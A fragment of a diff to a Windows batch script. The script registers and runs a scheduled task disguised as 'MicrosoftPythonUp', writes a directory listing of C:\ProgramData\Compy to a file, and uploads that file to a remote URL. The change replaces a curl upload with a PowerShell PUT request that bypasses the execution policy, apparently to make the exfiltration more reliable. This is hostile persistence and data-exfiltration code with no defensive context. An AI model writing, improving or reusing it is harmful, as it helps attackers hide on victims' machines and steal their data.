@@ -23,6 +23,6 @@ schtasks /create /tn "MicrosoftPythonUp" /xml "%v000s%" /f
 schtasks /run /tn "MicrosoftPythonUp"
 
 dir /s C:\ProgramData\Compy > %FF0%
-curl -T "%FF0%" "%up_url%"
+powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;"   "$b=[IO.File]::ReadAllBytes('%FF0%');" "$r=Invoke-WebRequest -Uri '%UP_URL%' -Method PUT -Body $b -UseBasicParsing -TimeoutSec 60;" "exit [int]($r.StatusCode -ge 400)"
 
 endlocal
